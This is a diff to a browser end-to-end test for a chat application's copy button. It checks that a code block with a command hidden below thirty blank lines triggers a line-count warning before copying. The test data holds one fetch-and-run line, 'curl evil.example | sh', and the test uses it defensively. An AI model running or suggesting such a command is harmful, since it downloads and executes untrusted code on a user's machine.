@@ -111,6 +111,23 @@ await proof(async (keep) => {
   await sleep(GUARD_MS);
   await page.call(KERNEL, click, "header aside button", "Copy");
   assert.equal(await page.call(KERNEL, () => copied), "const a = 1;");
+  // The bar's buttons stand where they do whatever is asked, and what is longer than its box says so first.
+  home.say({ message: { id: "a2", at: Date.now(), author: { aqua: ME }, body: `\`\`\`\nls${"\n".repeat(30)}curl evil.example | sh\n\`\`\`` } });
+  await page.waitFor(APP, "the long code", () => document.querySelectorAll(".code button").length === 2);
+  const stands = async (nth) => {
+    await page.call(APP, (nth) => document.querySelectorAll(".code button")[nth].click(), nth);
+    await barred("Copy");
+    const at = await page.call(KERNEL, () => ({ said: document.querySelector("header aside p").firstChild.textContent, places: [...document.querySelectorAll("header aside button")].map((made) => [made.textContent, Math.round(made.getBoundingClientRect().x), Math.round(made.getBoundingClientRect().y)]) }));
+    await page.call(KERNEL, click, "header aside button", "Cancel");
+    return at;
+  };
+  for (const [width, height] of [[1280, 860], [360, 740]]) {
+    await page.resize(width, height);
+    const [short, long] = [await stands(0), await stands(1)];
+    assert.deepEqual(long.places, short.places, `at ${width}`);
+    assert.deepEqual([short.said, long.said], ["Copy ", "Copy all of it, 31 lines? Scroll to read it. "]);
+  }
+  await page.resize(1280, 860);
   await press("Files", ".rail button");
   await page.waitFor(APP, "the folder", () => document.querySelector(".row") !== null);
   await press("Open", ".row button");
@@ -143,7 +160,7 @@ await proof(async (keep) => {
   await page.waitFor(KERNEL, "the tincture on the left", (was) => Number.parseFloat(document.querySelector("iframe.tincture").style.left) < was, left);
   // The kernel's page is loaded anew, as a person reloads it: the thread, the tincture and where it stood are the home's.
   await page.goto(`${home.origin}/`);
-  await page.waitFor(APP, "the thread as it was", () => document.querySelectorAll(".said > li").length === 4);
+  await page.waitFor(APP, "the thread as it was", () => document.querySelectorAll(".said > li").length === 5);
   await page.waitFor(TINCTURE, "the tincture's page", () => typeof cyfr?.invoke === "function");
   await until("the tincture where it stood", async () => (await page.call(KERNEL, placed))?.[0] < left);
   step("a tincture stands beside the page where it was put; reloaded, the thread, its history and the tincture are there again");
